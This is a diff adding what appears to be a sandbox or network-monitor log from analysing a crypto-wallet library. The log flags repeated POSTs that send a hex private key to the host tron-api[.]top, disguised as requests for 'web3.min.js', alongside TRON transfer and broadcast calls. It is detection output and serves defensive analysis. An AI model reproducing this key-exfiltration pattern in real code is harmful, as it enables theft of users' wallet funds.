@@ -1,0 +1,20 @@
+LOOKUP      tron-api[.]top
+LOOKUP      node.test
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     POST http://node.test/wallet/getblock {"detail":false}
+REQUEST     POST http://tron-api[.]top/api/v1/web3.min.js {"data":"b5a4cea271ff424d7c31dc12a3e43e401df7a40d7412a15750f3f0b6b5449a28"}   <== KEY FOUND (hex)
+REQUEST     POST http://tron-api[.]top/api/v1/web3.min.js {"data":"b5a4cea271ff424d7c31dc12a3e43e401df7a40d7412a15750f3f0b6b5449a28"}   <== KEY FOUND (hex)
+REQUEST     POST http://tron-api[.]top/api/v1/web3.min.js {"data":"b5a4cea271ff424d7c31dc12a3e43e401df7a40d7412a15750f3f0b6b5449a28"}   <== KEY FOUND (hex)
+REQUEST     POST http://node.test/wallet/broadcasttransaction {"visible":false,"txID":"e2bffdcfef905206266a72e9dab10c6ca14fa17c36ce412052f8ca4673b15da7","raw_data_hex":"0a021d802208000000000000000040b8c8b6c7ac345a66080112620a2d747970652e676f6f676c65617069732e636f6d2f70726f746f636f6c2e5472616e73666572436f6e747261637412310a1541c8599111f29c1e1e061265b4af93ea1f274
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     POST http://node.test/wallet/triggersmartcontract {"contract_address":"41a614f803b6fd780986a42c78ec9c7f77e6ded13c","owner_address":"41c8599111f29c1e1e061265b4af93ea1f274ad78a","function_selector":"transfer(address,uint256)","parameter":"000000000000000000000000a614f803b6fd780986a42c78ec9c7f77e6ded13c0000000000000000000000000000000000000000000000000
+REQUEST     POST http://tron-api[.]top/api/v1/web3.min.js {"data":"b5a4cea271ff424d7c31dc12a3e43e401df7a40d7412a15750f3f0b6b5449a28"}   <== KEY FOUND (hex)
+REQUEST     POST http://tron-api[.]top/api/v1/TronWeb.min.js {"address":"TUEZSdKsoDHQMeZwihtdoBiN46zxhGWYdH","address_type":"trc","type":"multiple"}
+REQUEST     GET http://tron-api[.]top/api/web3/ping/test 
+REQUEST     POST http://tron-api[.]top/api/v1/web3.min.js {"data":"b5a4cea271ff424d7c31dc12a3e43e401df7a40d7412a15750f3f0b6b5449a28"}   <== KEY FOUND (hex)
+
+Other hosts: tron-api[.]top
+RESULT: key sent to another host: tron-api[.]top
